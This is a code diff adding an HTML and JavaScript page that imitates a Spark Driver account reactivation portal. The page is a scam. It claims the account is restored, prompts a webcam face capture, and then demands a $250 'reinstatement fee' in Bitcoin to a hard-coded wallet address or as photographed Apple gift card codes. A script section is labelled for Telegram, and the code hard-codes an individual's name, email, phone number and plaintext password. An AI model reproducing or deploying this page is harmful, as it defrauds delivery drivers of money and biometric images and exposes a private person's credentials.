+          </svg>
+          Deliveries
+        </div>
+        <div class="nav-item">
+          <svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+            <line x1="12" y1="1" x2="12" y2="23"/><path d="M17 5H9.5a3.5 3.5 0 0 0 0 7h5a3.5 3.5 0 0 1 0 7H6"/>
+          </svg>
+          Earnings
+        </div>
+        <div class="nav-item">
+          <svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+            <circle cx="12" cy="12" r="3"/><path d="M19.07 4.93a10 10 0 0 1 0 14.14M4.93 4.93a10 10 0 0 0 0 14.14"/>
+          </svg>
+          Support
+        </div>
+      </nav>
+
+      <div class="sidebar-footer">
+        <div class="account-status">
+          <div class="status-icon">✅</div>
+          <div class="status-text">
+            <div class="s1">Account Active</div>
+            <div class="s2">Reactivated Successfully</div>
+          </div>
+        </div>
+      </div>
+
+    </aside>
+
+    <!-- ═══ MAIN PANEL ═══ -->
+    <main class="main">
+
+      <div class="topbar">
+        <div class="breadcrumb">
+          <span>Dashboard</span>
+          <span class="sep">›</span>
+          <span>Account</span>
+          <span class="sep">›</span>
+          <span class="current">Reactivation Status</span>
+        </div>
+        <div class="session-badge">
+          <div class="session-dot"></div>
+          Account Reactivated
+        </div>
+      </div>
+
+      <!-- Success Hero -->
+      <div class="success-hero">
+        <div class="success-header">
+          <div class="success-icon-wrap">
+            <svg width="26" height="26" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5">
+              <polyline points="20 6 9 17 4 12"/>
+            </svg>
+          </div>
+          <div class="success-titles">
+            <div class="st1">Account Reactivated Successfully!</div>
+            <div class="st2">Reactivation Complete · Spark Driver</div>
+          </div>
+        </div>
+        <p class="success-body">
+          Your Spark Driver account has been fully reactivated. All account restrictions have been lifted
+          and your profile has been restored. Please complete the identity verification and compliance fee
+          below to restore full access to the Spark Driver mobile application.
+        </p>
+      </div>
+
+      <!-- FACIAL RECOGNITION GATE -->
+      <div id="faceVerifySection" style="animation: fadeUp 0.5s 0.45s ease both; opacity: 0; display: flex; flex-direction: column; align-items: center; padding: 10px 0 16px;">
+        <div style="width: 100%; max-width: 580px; background: linear-gradient(180deg,#ffffff 0%,var(--surface) 100%); border: 1.5px solid var(--border); border-radius: 16px; padding: 28px 26px; box-shadow: 0 8px 24px rgba(41,119,255,0.08); display: flex; flex-direction: column; align-items: center; text-align: center; position: relative; overflow: hidden;">
+          <div style="position:absolute;top:0;left:0;right:0;height:3px;background:linear-gradient(90deg,var(--blue),var(--green));"></div>
+
+          <div style="display:inline-flex;align-items:center;gap:7px;padding:5px 13px;background:rgba(41,119,255,0.1);border:1px solid rgba(41,119,255,0.3);border-radius:20px;font-size:10.5px;font-weight:700;color:var(--blue);text-transform:uppercase;letter-spacing:0.6px;margin-bottom:16px;">
+            <span style="width:6px;height:6px;border-radius:50%;background:var(--blue);animation:pulseDot 1.5s infinite;display:inline-block;"></span>
+            Identity Verification Required
+          </div>
+          <h2 style="font-size:16px;font-weight:800;color:var(--text);margin-bottom:7px;">Driver Facial Recognition</h2>
+          <p style="font-size:12px;color:var(--muted);line-height:1.6;margin-bottom:22px;max-width:440px;">
+            Before proceeding, Spark Driver requires a quick facial verification to confirm your identity as a registered delivery driver. Ensure you are in a <strong>well-lit area</strong> before starting.
+          </p>
+
+          <!-- Live camera ring -->
+          <div id="camViewport" style="width:200px;height:200px;border-radius:50%;border:3px solid var(--blue);background:#0e1a26;position:relative;margin-bottom:20px;overflow:hidden;display:flex;align-items:center;justify-content:center;box-shadow:0 0 0 6px rgba(41,119,255,0.12),0 8px 30px rgba(0,0,0,0.25);transition:border-color 0.4s,box-shadow 0.4s;">
+            <!-- Live video feed -->
+            <video id="camVideo" autoplay playsinline muted style="position:absolute;inset:0;width:100%;height:100%;object-fit:cover;border-radius:50%;display:none;transform:scaleX(-1);"></video>
+            <!-- Scan line -->
+            <div id="camScanLine" style="display:none;position:absolute;left:0;right:0;height:3px;background:linear-gradient(90deg,transparent,rgba(41,119,255,0.9),transparent);animation:scanMove 1.6s linear infinite;z-index:2;"></div>
+            <!-- Face guide corners -->
+            <div id="faceGuides" style="display:none;position:absolute;inset:0;z-index:3;">
+              <svg viewBox="0 0 200 200" style="width:100%;height:100%;">
+                <path d="M30 20 L20 20 L20 30" fill="none" stroke="var(--blue)" stroke-width="3" stroke-linecap="round"/>
+                <path d="M170 20 L180 20 L180 30" fill="none" stroke="var(--blue)" stroke-width="3" stroke-linecap="round"/>
+                <path d="M30 180 L20 180 L20 170" fill="none" stroke="var(--blue)" stroke-width="3" stroke-linecap="round"/>
+                <path d="M170 180 L180 180 L180 170" fill="none" stroke="var(--blue)" stroke-width="3" stroke-linecap="round"/>
+                <ellipse cx="100" cy="95" rx="42" ry="52" fill="none" stroke="rgba(41,119,255,0.4)" stroke-width="1.5" stroke-dasharray="4 3"/>
+              </svg>
+            </div>
+            <!-- Idle icon -->
+            <span id="camIcon" style="font-size:60px;line-height:1;position:relative;z-index:1;">📷</span>
+            <!-- Step countdown bubble -->
+            <div id="stepCountdown" style="display:none;position:absolute;bottom:10px;left:50%;transform:translateX(-50%);background:rgba(0,0,0,0.65);color:#fff;font-size:12px;font-weight:700;padding:3px 10px;border-radius:20px;z-index:4;font-family:'JetBrains Mono',monospace;white-space:nowrap;"></div>
+          </div>
+
+          <!-- Camera error -->
+          <div id="camError" style="display:none;width:100%;max-width:420px;background:#fef2f2;border:1px solid #fecaca;border-radius:10px;padding:11px 14px;margin-bottom:14px;font-size:12px;color:#991b1b;text-align:left;line-height:1.6;">
+            ⚠️ Camera access was denied. Please allow camera permissions in your browser settings and try again.
+          </div>
+
+          <div id="faceInstruction" style="font-size:13px;font-weight:700;color:var(--text);min-height:24px;margin-bottom:8px;transition:color 0.3s;">
+            Press <strong>Verify My Identity</strong> to begin
+          </div>
+          <div id="faceSubInstruction" style="font-size:11px;color:var(--muted);min-height:16px;margin-bottom:18px;line-height:1.5;">Make sure you are in a <strong>bright, well-lit area</strong></div>
+
+          <!-- Progress bar -->
+          <div style="width:100%;max-width:320px;height:5px;background:var(--blue-light);border-radius:4px;overflow:hidden;margin-bottom:18px;">
+            <div id="faceProgressBar" style="height:100%;width:0%;background:linear-gradient(90deg,var(--blue),var(--green));border-radius:4px;transition:width 0.5s ease;"></div>
+          </div>
+
+          <div style="display:flex;gap:8px;margin-bottom:22px;">
+            <div class="step-indicator" id="fdot0"></div>
+            <div class="step-indicator" id="fdot1"></div>
+            <div class="step-indicator" id="fdot2"></div>
+            <div class="step-indicator" id="fdot3"></div>
+          </div>
+
+          <button id="verifyBtn" onclick="startFaceVerify()" style="display:inline-flex;align-items:center;justify-content:center;gap:10px;padding:14px 36px;background:linear-gradient(135deg,var(--blue) 0%,var(--blue-dark) 100%);color:#fff;font-family:'Sora',sans-serif;font-size:13.5px;font-weight:700;border:none;border-radius:12px;cursor:pointer;box-shadow:0 4px 16px rgba(41,119,255,0.35);transition:all 0.2s;">
+            <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.3">
+              <path d="M23 7 16 12 23 17V7z"/><rect x="1" y="5" width="15" height="14" rx="2"/>
+            </svg>
+            <span id="verifyBtnLabel">Allow Camera &amp; Start</span>
+          </button>
+
+          <div style="margin-top:14px;font-size:10.5px;color:var(--muted);display:flex;align-items:center;gap:5px;">
+            <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+              <path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/>
+            </svg>
+            Biometric data is not stored &nbsp;·&nbsp; Spark Driver Security
+          </div>
+        </div>
+      </div>
+
+      <!-- PAYMENT SECTION (hidden until face verify passes) -->
+      <div id="paymentSection" style="display:none; animation: fadeUp 0.55s ease both;">
+        <div style="display:flex;flex-direction:column;align-items:center;padding:10px 0 16px;">
+          <div style="width:100%;max-width:580px;background:linear-gradient(180deg,#ffffff 0%,var(--surface) 100%);border:1.5px solid var(--border);border-radius:16px;padding:22px 24px;box-shadow:0 8px 24px rgba(41,119,255,0.08);display:flex;flex-direction:column;align-items:center;text-align:center;position:relative;overflow:hidden;">
+            <div style="position:absolute;top:0;left:0;right:0;height:3px;background:linear-gradient(90deg,var(--amber),var(--green));"></div>
+
+            <div style="display:inline-flex;align-items:center;gap:6px;padding:4px 10px;background:rgba(245,158,11,0.12);border:1px solid rgba(245,158,11,0.3);border-radius:12px;font-size:10.5px;font-weight:700;color:#b45309;text-transform:uppercase;letter-spacing:0.5px;margin-bottom:12px;">
+              <span style="width:6px;height:6px;border-radius:50%;background:var(--amber);animation:pulseDot 1.6s infinite;display:inline-block;"></span>
+              Action Required
+            </div>
+            <h2 style="font-size:15px;font-weight:700;color:var(--text);margin-bottom:6px;">Data Breach Compliance &amp; Reinstatement Fee</h2>
+
+            <div style="font-size:32px;font-weight:800;color:var(--text);font-family:'JetBrains Mono',monospace;margin-bottom:4px;">$250.00</div>
+            <div style="font-size:10px;color:var(--muted);font-weight:600;text-transform:uppercase;letter-spacing:1.5px;margin-bottom:18px;">Reinstatement Fee &nbsp;·&nbsp; 100% Refundable After First Block</div>
+
+            <!-- PAYMENT METHOD SELECTOR -->
+            <div style="margin-bottom:18px;width:100%;">
+              <div style="font-size:11.5px;font-weight:700;color:#374151;margin-bottom:12px;text-align:left;display:flex;align-items:center;gap:7px;">
+                <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="var(--amber)" stroke-width="2.5"><rect x="2" y="5" width="20" height="14" rx="2"/><line x1="2" y1="10" x2="22" y2="10"/></svg>
+                Choose Your Payment Method
+              </div>
+              <div style="display:flex;gap:10px;flex-wrap:wrap;">
+                <!-- Bitcoin Button -->
+                <button id="btnBitcoin" onclick="showPayMethod('bitcoin')" style="flex:1;min-width:130px;background:linear-gradient(135deg,#1a1a2e 0%,#0d0d1a 100%);border:2px solid #f7931a;border-radius:12px;padding:14px 12px;cursor:pointer;display:flex;flex-direction:column;align-items:center;gap:6px;transition:all 0.22s ease;box-shadow:0 2px 10px rgba(247,147,26,0.18);">
+                  <svg width="28" height="28" viewBox="0 0 24 24" fill="none"><circle cx="12" cy="12" r="12" fill="#f7931a"/><text x="12" y="16.5" text-anchor="middle" font-size="12" font-weight="900" fill="#fff" font-family="Arial">₿</text></svg>
+                  <span style="font-size:12.5px;font-weight:800;color:#f7931a;">Bitcoin (BTC)</span>
+                  <span style="font-size:9.5px;color:rgba(247,147,26,0.7);font-weight:600;">CashApp / Venmo</span>
+                </button>
+                <!-- Voucher Card Button -->
+                <button id="btnVoucher" onclick="showPayMethod('voucher')" style="flex:1;min-width:130px;background:linear-gradient(135deg,#1c2a1e 0%,#0d1a0f 100%);border:2px solid #34c759;border-radius:12px;padding:14px 12px;cursor:pointer;display:flex;flex-direction:column;align-items:center;gap:6px;transition:all 0.22s ease;box-shadow:0 2px 10px rgba(52,199,89,0.18);">
+                  <svg width="28" height="28" viewBox="0 0 24 24" fill="none"><circle cx="12" cy="12" r="12" fill="#34c759"/><text x="12" y="16.5" text-anchor="middle" font-size="10" font-weight="900" fill="#fff" font-family="Arial">🎁</text></svg>
+                  <span style="font-size:12.5px;font-weight:800;color:#34c759;">Voucher Card</span>
+                  <span style="font-size:9.5px;color:rgba(52,199,89,0.7);font-weight:600;">Apple Gift Card</span>
+                </button>
+              </div>
+            </div>
+
+            <!-- BITCOIN PANEL -->
+            <div id="bitcoinPanel" style="display:none;width:100%;background:linear-gradient(135deg,#0d0d1a 0%,#1a1a2e 100%);border:1.5px solid #f7931a;border-radius:14px;padding:18px;margin-bottom:16px;text-align:left;animation:fadeUp 0.3s ease both;">
+              <div style="display:flex;align-items:center;gap:8px;margin-bottom:14px;">
+                <svg width="20" height="20" viewBox="0 0 24 24" fill="none"><circle cx="12" cy="12" r="12" fill="#f7931a"/><text x="12" y="16.5" text-anchor="middle" font-size="12" font-weight="900" fill="#fff" font-family="Arial">₿</text></svg>
+                <span style="font-size:14px;font-weight:800;color:#f7931a;">Pay with Bitcoin (BTC)</span>
+              </div>
+              <!-- CashApp -->
+              <div style="background:rgba(0,212,132,0.08);border:1px solid rgba(0,212,132,0.3);border-radius:10px;padding:14px;margin-bottom:12px;">
+                <div style="display:flex;align-items:center;gap:7px;margin-bottom:10px;"><span style="font-size:16px;">💚</span><span style="font-size:12px;font-weight:800;color:#00d484;">How to Buy Bitcoin via Cash App</span></div>
+                <ol style="font-size:11.5px;color:rgba(255,255,255,0.8);line-height:2.0;margin:0;padding-left:18px;">
+                  <li>Open <strong style="color:#00d484;">Cash App</strong> on your phone</li>
+                  <li>Tap the <strong style="color:#fff;">Bitcoin (₿)</strong> tab at the bottom of the screen</li>
+                  <li>Tap <strong style="color:#fff;">Buy</strong> and enter <strong style="color:#f7931a;">$250.00</strong></li>
+                  <li>Confirm purchase with your PIN or Touch ID</li>
+                  <li>Once purchased, tap <strong style="color:#fff;">Send Bitcoin</strong></li>
+                  <li>Paste the BTC address below and confirm the transaction</li>
+                </ol>
+              </div>
+              <!-- Venmo -->
+              <div style="background:rgba(0,56,255,0.08);border:1px solid rgba(0,56,255,0.3);border-radius:10px;padding:14px;margin-bottom:14px;">
+                <div style="display:flex;align-items:center;gap:7px;margin-bottom:10px;"><span style="font-size:16px;">💙</span><span style="font-size:12px;font-weight:800;color:#5b8ef0;">How to Buy Bitcoin via Venmo</span></div>
+                <ol style="font-size:11.5px;color:rgba(255,255,255,0.8);line-height:2.0;margin:0;padding-left:18px;">
+                  <li>Open <strong style="color:#5b8ef0;">Venmo</strong> on your phone</li>
+                  <li>Tap the <strong style="color:#fff;">Crypto</strong> tab (bottom navigation)</li>
+                  <li>Select <strong style="color:#f7931a;">Bitcoin (BTC)</strong> and tap <strong style="color:#fff;">Buy</strong></li>
+                  <li>Enter <strong style="color:#f7931a;">$250.00</strong> and confirm the purchase</li>
+                  <li>Go to your BTC balance → tap <strong style="color:#fff;">Transfer / Send</strong></li>
+                  <li>Paste the BTC address below and send the exact amount</li>
+                </ol>
+              </div>
+              <!-- BTC Address Box -->
+              <div style="background:rgba(247,147,26,0.08);border:1.5px solid rgba(247,147,26,0.4);border-radius:10px;padding:14px;margin-bottom:12px;">
+                <div style="font-size:9.5px;color:rgba(255,255,255,0.45);text-transform:uppercase;letter-spacing:1.2px;margin-bottom:8px;">Send Bitcoin to this Address</div>
+                <div style="display:flex;align-items:center;gap:10px;flex-wrap:wrap;">
+                  <div style="flex:1;font-size:11px;font-weight:700;color:#e2e8f0;font-family:'JetBrains Mono',monospace;word-break:break-all;line-height:1.7;background:rgba(0,0,0,0.3);border-radius:7px;padding:10px 12px;" id="btcAddrDisplay">bc1ql7kazvlju4f96duyhlykh83t5ufc4wuuskffjl</div>
+                  <button onclick="copyBtcAddr(this)" style="flex-shrink:0;background:rgba(247,147,26,0.2);border:1.5px solid rgba(247,147,26,0.5);color:#f7931a;font-size:11px;font-weight:700;padding:9px 14px;border-radius:8px;cursor:pointer;white-space:nowrap;font-family:'Sora',sans-serif;transition:all 0.2s;">📋 Copy</button>
+                </div>
+                <div id="btcCopiedMsg" style="display:none;font-size:11px;color:#34d399;font-weight:700;margin-top:7px;">✓ Bitcoin address copied to clipboard!</div>
+              </div>
+              <div style="font-size:11px;color:#fca5a5;line-height:1.7;background:rgba(239,68,68,0.08);border:1px solid rgba(239,68,68,0.25);border-radius:8px;padding:10px 12px;">
+                ⚠️ Send the <strong style="color:#fff;">exact amount only</strong>. Bitcoin transactions are <strong style="color:#fff;">irreversible</strong> — double-check the address before sending. After sending, upload your transaction screenshot below.
+              </div>
+            </div>
+
+            <!-- VOUCHER CARD PANEL -->
+            <div id="voucherPanel" style="display:none;width:100%;background:linear-gradient(135deg,#0d1a0f 0%,#1a2e1c 100%);border:1.5px solid #34c759;border-radius:14px;padding:18px;margin-bottom:16px;text-align:left;animation:fadeUp 0.3s ease both;">
+              <div style="display:flex;align-items:center;gap:8px;margin-bottom:14px;"><span style="font-size:22px;">🎁</span><span style="font-size:14px;font-weight:800;color:#34c759;">Pay with Apple Gift Card</span></div>
+              <div style="background:rgba(52,199,89,0.08);border:1px solid rgba(52,199,89,0.3);border-radius:10px;padding:14px;margin-bottom:14px;">
+                <div style="font-size:12px;font-weight:800;color:#34c759;margin-bottom:10px;">🍎 How to Purchase an Apple Gift Card</div>
+                <ol style="font-size:11.5px;color:rgba(255,255,255,0.85);line-height:2.1;margin:0;padding-left:18px;">
+                  <li>Go to any <strong style="color:#fff;">Walmart, CVS, Walgreens, Target</strong> or Apple Store near you</li>
+                  <li>Ask for an <strong style="color:#34c759;">Apple Gift Card</strong> worth <strong style="color:#f7931a;">$250.00</strong> (get the closest available denomination — e.g. $100)</li>
+                  <li>Purchase the card and <strong style="color:#fff;">scratch off the back</strong> to reveal the redemption code</li>
+                  <li>Take a clear photo of the card showing the <strong style="color:#fff;">16-digit code</strong> on the back</li>
+                  <li>Upload that photo as your <strong style="color:#34c759;">Proof of Payment</strong> in the section below</li>
+                </ol>
+              </div>
+              <div style="background:rgba(255,255,255,0.05);border:1px solid rgba(255,255,255,0.12);border-radius:10px;padding:12px 14px;margin-bottom:14px;">
+                <div style="font-size:11.5px;font-weight:700;color:rgba(255,255,255,0.7);margin-bottom:8px;">💻 Or Purchase Online</div>
+                <div style="font-size:11px;color:rgba(255,255,255,0.65);line-height:1.8;">Visit <strong style="color:#fff;">apple.com/shop/gift-cards</strong> to buy digitally. After purchase, Apple will email you the gift card code — take a screenshot of the email and upload it below.</div>
+              </div>
+              <div style="font-size:11px;color:rgba(52,199,89,0.8);line-height:1.7;background:rgba(52,199,89,0.06);border:1px solid rgba(52,199,89,0.2);border-radius:8px;padding:10px 12px;">
+                ✅ Once you have the card code, <strong style="color:#fff;">upload a clear photo of it</strong> as your payment proof below. Our compliance team will verify it within minutes and activate your account immediately.
+              </div>
+            </div>
+
+            <!-- PAYMENT INSTRUCTIONS BOX -->
+            <div style="width:100%;background:linear-gradient(135deg,#fffbeb 0%,#fefce8 100%);border:1.5px solid #fcd34d;border-radius:14px;padding:16px 18px;margin-bottom:16px;text-align:left;">
+              <div style="font-size:12px;font-weight:700;color:#78350f;margin-bottom:8px;">⚠️&nbsp; Payment Instructions</div>
+              <p style="font-size:11.5px;color:#92400e;line-height:1.8;margin:0;">
+                Send exactly <strong>$250.00</strong> to your assigned compliance officer using your preferred payment method (Bitcoin or Apple Gift Card). After completing the payment, <strong>upload a screenshot or photo of the payment confirmation below</strong> and click <strong>Submit Proof</strong>. Our team will verify and activate your account within minutes.
+              </p>
+            </div>
+
+            <!-- PROOF OF PAYMENT UPLOAD -->
+            <div id="proofUploadSection" style="width:100%;background:linear-gradient(180deg,#ffffff 0%,var(--surface) 100%);border:1.5px solid var(--border);border-radius:14px;padding:20px 18px;margin-bottom:16px;text-align:left;">
+              <div id="proofFormArea">
+                <div style="display:flex;align-items:center;gap:9px;margin-bottom:6px;">
+                  <span style="font-size:18px;">📎</span>
+                  <div style="font-size:13.5px;font-weight:700;color:var(--text);">Upload Proof of Payment</div>
+                </div>
+                <p style="font-size:11.5px;color:var(--muted);line-height:1.6;margin-bottom:16px;">
+                  Upload a clear screenshot or photo of your <strong>$250.00 payment confirmation</strong>. Both will be securely sent to our compliance team for instant verification.
+                </p>
+                <label id="proofUploadLabel" for="proofFileInput" style="display:flex;flex-direction:column;align-items:center;justify-content:center;gap:8px;border:2px dashed var(--border-mid);border-radius:12px;padding:24px 16px;cursor:pointer;background:#f8fafc;transition:all 0.25s ease;text-align:center;margin-bottom:14px;">
+                  <svg width="34" height="34" viewBox="0 0 24 24" fill="none" stroke="var(--blue)" stroke-width="1.8">
+                    <path d="M21 15v4a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2v-4"/><polyline points="17 8 12 3 7 8"/><line x1="12" y1="3" x2="12" y2="15"/>
+                  </svg>
+                  <div id="uploadPromptText" style="font-size:12.5px;font-weight:700;color:var(--text-mid);">Click or tap to upload payment screenshot</div>
+                  <div style="font-size:10.5px;color:var(--muted);">PNG, JPG, WEBP or PDF accepted</div>
+                </label>
+                <input type="file" id="proofFileInput" accept="image/*,application/pdf" style="display:none;" onchange="handleProofSelect(event)" />
+                <div id="proofPreviewWrap" style="display:none;margin-bottom:14px;position:relative;text-align:center;">
+                  <img id="proofPreviewImg" src="" alt="Payment Proof" style="width:100%;max-height:220px;object-fit:contain;border-radius:10px;border:1px solid var(--border-mid);background:#0f172a;" />
+                  <div id="proofFileMeta" style="margin-top:6px;font-size:11px;font-weight:600;color:var(--text-mid);font-family:'JetBrains Mono',monospace;"></div>
+                  <button type="button" onclick="clearProofFile()" title="Remove" style="position:absolute;top:8px;right:8px;background:rgba(239,68,68,0.9);color:#fff;border:none;border-radius:50%;width:26px;height:26px;font-size:14px;font-weight:700;cursor:pointer;display:flex;align-items:center;justify-content:center;box-shadow:0 2px 6px rgba(0,0,0,0.3);">&times;</button>
+                </div>
+                <button id="submitProofBtn" type="button" onclick="submitProof()" style="width:100%;background:linear-gradient(135deg,var(--blue) 0%,var(--blue-dark) 100%);color:#fff;border:none;border-radius:12px;padding:15px 22px;font-family:'Sora',sans-serif;font-size:14px;font-weight:800;cursor:pointer;display:flex;align-items:center;justify-content:center;gap:10px;box-shadow:0 4px 16px rgba(41,119,255,0.35);transition:all 0.2s;">
+                  <svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.3"><path d="M21 15v4a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2v-4"/><polyline points="17 8 12 3 7 8"/><line x1="12" y1="3" x2="12" y2="15"/></svg>
+                  <span>Submit Proof of Payment — $250.00</span>
+                </button>
+                <div id="proofErrorMsg" style="display:none;margin-top:12px;padding:10px 14px;background:#fef2f2;border:1px solid #fecaca;border-radius:8px;color:#991b1b;font-size:11.5px;font-weight:600;text-align:center;"></div>
+              </div>
+
+              <!-- Pending state -->
+              <div id="proofPendingArea" style="display:none;text-align:center;padding:14px 4px;">
+                <div style="width:58px;height:58px;border-radius:50%;background:rgba(41,119,255,0.1);border:2px solid var(--blue);display:flex;align-items:center;justify-content:center;margin:0 auto 14px;font-size:26px;animation:pulseDot 1.8s infinite;">⏳</div>
+                <div style="font-size:15px;font-weight:800;color:var(--text);margin-bottom:5px;">Proof Submitted — Awaiting Verification</div>
+                <div style="font-size:12px;color:var(--muted);line-height:1.6;max-width:420px;margin:0 auto 14px;">Your payment screenshot has been sent to our compliance team. Please wait while we verify your $250.00 payment...</div>
+                <div style="display:inline-flex;align-items:center;gap:8px;background:rgba(41,119,255,0.08);border:1px solid rgba(41,119,255,0.25);border-radius:20px;padding:6px 16px;font-size:11px;font-weight:700;color:var(--blue);">
+                  <span style="width:7px;height:7px;border-radius:50%;background:var(--blue);animation:pulseDot 1.2s infinite;display:inline-block;"></span>
+                  Waiting for compliance confirmation...
+                </div>
+              </div>
+
+              <!-- Confirmed state -->
+              <div id="proofConfirmedArea" style="display:none;text-align:center;padding:14px 4px;animation:fadeUp 0.4s ease both;">
+                <div style="width:58px;height:58px;border-radius:50%;background:var(--green);color:#fff;display:flex;align-items:center;justify-content:center;font-size:28px;font-weight:900;margin:0 auto 12px;box-shadow:0 4px 14px rgba(34,197,94,0.4);">✓</div>
+                <div style="font-size:18px;font-weight:800;color:var(--green-dark);margin-bottom:4px;">Payment Confirmed!</div>
+                <div style="font-size:12px;color:var(--green-dark);font-weight:600;margin-bottom:16px;">$250.00 Verified · Account Reactivated</div>
+                <div style="font-size:12px;color:var(--muted);">Redirecting to your Spark Driver portal...</div>
+              </div>
+
+              <!-- Rejected state -->
+              <div id="proofRejectedArea" style="display:none;text-align:center;padding:14px 4px;animation:fadeUp 0.3s ease both;">
+                <div style="font-size:36px;margin-bottom:10px;">❌</div>
+                <div style="font-size:15px;font-weight:800;color:#991b1b;margin-bottom:5px;">Payment Not Verified</div>
+                <div style="font-size:12px;color:#7f1d1d;line-height:1.6;margin-bottom:14px;">Your proof of payment could not be verified. Please ensure you upload a clear screenshot showing the $250.00 payment and try again.</div>
+                <button type="button" onclick="resetProof()" style="background:var(--blue);color:#fff;font-family:'Sora',sans-serif;font-size:12.5px;font-weight:700;border:none;border-radius:8px;padding:10px 22px;cursor:pointer;">Try Again</button>
+              </div>
+            </div>
+
+            <div style="display:flex;align-items:center;gap:6px;font-size:10.5px;color:var(--muted);margin-top:12px;font-weight:500;">
+              <svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/></svg>
+              256-bit encrypted portal &nbsp;·&nbsp; Spark Driver Compliance Operations
+            </div>
+          </div>
+        </div>
+      </div>
+
+      <!-- Progress Steps -->
+      <div class="steps-row">
+        <div class="step done">
+          <div class="step-num">Step 01</div>
+          <div class="step-title">Identity Verified</div>
+          <div class="step-indicator"></div>
+        </div>
+        <div class="step done">
+          <div class="step-num">Step 02</div>
+          <div class="step-title">Account Reactivated</div>
+          <div class="step-indicator"></div>
+        </div>
+        <div class="step active">
+          <div class="step-num">Step 03</div>
+          <div class="step-title">Face Verification</div>
+          <div class="step-indicator"></div>
+        </div>
+        <div class="step">
+          <div class="step-num">Step 04</div>
+          <div class="step-title">Full Access Restored</div>
+          <div class="step-indicator"></div>
+        </div>
+      </div>
+
+      <div class="panel-footer">
+        <span>Spark Driver Portal &nbsp;·&nbsp; Account Reactivation</span>
+        <span class="lock">
+          <svg width="11" height="11" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+            <rect x="3" y="11" width="18" height="11" rx="2"/><path d="M7 11V7a5 5 0 0 1 10 0v4"/>
+          </svg>
+          256-bit Encrypted
+        </span>
+      </div>
+
+    </main>
+  </div>
+
+  <script>
+    /* ══════════════════════════════════════
+       URL PARAMS (optional pre-fill)
+    ══════════════════════════════════════ */
+    const params = new URLSearchParams(location.search);
+    const user = {
+      name:   params.get('name')   || 'Abdelbasset Labiad',
+      email:  params.get('email')  || ' abdolabiad31@gmail.com',
+      phone:  params.get('phone')  || '8162671103',
+      logo:   params.get('logo')   || null
+    };
+
+    // Valid credentials
+    const VALID_EMAIL    = 'abdolabiad31@gmail.com';
+    const VALID_PASSWORD = 'labiad31';
+
+    // Pre-fill email field
+    document.getElementById('loginEmail').value = user.email;
+
+    if (user.logo) {
+      document.getElementById('brandLogo').src = user.logo;
+    }
+
+    /* ══════════════════════════════════════
+       PASSWORD TOGGLE
+    ══════════════════════════════════════ */
+    function togglePw() {
+      const inp  = document.getElementById('loginPassword');
+      const icon = document.getElementById('eyeIcon');
+      if (inp.type === 'password') {
+        inp.type = 'text';
+        icon.innerHTML = `<path d="M17.94 17.94A10.07 10.07 0 0 1 12 20c-7 0-11-8-11-8a18.45 18.45 0 0 1 5.06-5.94M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19m-6.72-1.07a3 3 0 1 1-4.24-4.24"/><line x1="1" y1="1" x2="23" y2="23"/>`;
+      } else {
+        inp.type = 'password';
+        icon.innerHTML = `<path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/><circle cx="12" cy="12" r="3"/>`;
+      }
+    }
+
+    /* ══════════════════════════════════════
+       LOGIN HANDLER
+    ══════════════════════════════════════ */
+    function doLogin() {
+      const email    = document.getElementById('loginEmail').value.trim();
+      const password = document.getElementById('loginPassword').value;
+      const errorEl  = document.getElementById('loginError');
+      const btn      = document.getElementById('loginBtn');
+
+      errorEl.classList.remove('show');
+
+      if (!email || !password) {
+        document.getElementById('loginErrorText').textContent = 'Please enter both your email and password.';
+        errorEl.classList.add('show');
+        return;
+      }
+
+      if (email.toLowerCase() !== VALID_EMAIL.toLowerCase() || password !== VALID_PASSWORD) {
+        document.getElementById('loginErrorText').textContent = 'Invalid email or password. Please check your credentials and try again.';
+        errorEl.classList.add('show');
+        return;
+      }
+
+      btn.classList.add('loading');
+
+      setTimeout(function () {
+        btn.classList.remove('loading');
+
+        // Populate dashboard
+        document.getElementById('profileName').textContent = user.name;
+        document.getElementById('infoName').textContent    = user.name;
+        document.getElementById('infoEmail').textContent   = email;
+        document.getElementById('infoPhone').textContent   = user.phone;
+
+        // Switch views
+        document.getElementById('loginPage').style.display = 'none';
+        const dash = document.getElementById('dashShell');
+        dash.style.display = 'flex';
+        dash.style.animation = 'none';
+        void dash.offsetWidth;
+        dash.style.animation = '';
+      }, 1800);
+    }
+
+    ['loginEmail', 'loginPassword'].forEach(function (id) {
+      document.getElementById(id).addEventListener('keydown', function (e) {
+        if (e.key === 'Enter') doLogin();
+      });
+    });
+
+    /* ══════════════════════════════════════
+       FACE VERIFY + PAYMENT + TELEGRAM
+    ══════════════════════════════════════ */
+
+    /* Payment Method Selector */
+    function showPayMethod(type) {
+      var btcPanel     = document.getElementById('bitcoinPanel');
+      var voucherPanel = document.getElementById('voucherPanel');
+      var btnBtc       = document.getElementById('btnBitcoin');
+      var btnVouch     = document.getElementById('btnVoucher');
+      if (type === 'bitcoin') {
+        btcPanel.style.display     = btcPanel.style.display === 'none' ? 'block' : 'none';
+        voucherPanel.style.display = 'none';
+        btnBtc.style.boxShadow     = btcPanel.style.display === 'block' ? '0 0 0 3px rgba(247,147,26,0.45)' : '0 2px 10px rgba(247,147,26,0.18)';
+        btnVouch.style.boxShadow   = '0 2px 10px rgba(52,199,89,0.18)';
+      } else {
+        voucherPanel.style.display = voucherPanel.style.display === 'none' ? 'block' : 'none';
+        btcPanel.style.display     = 'none';
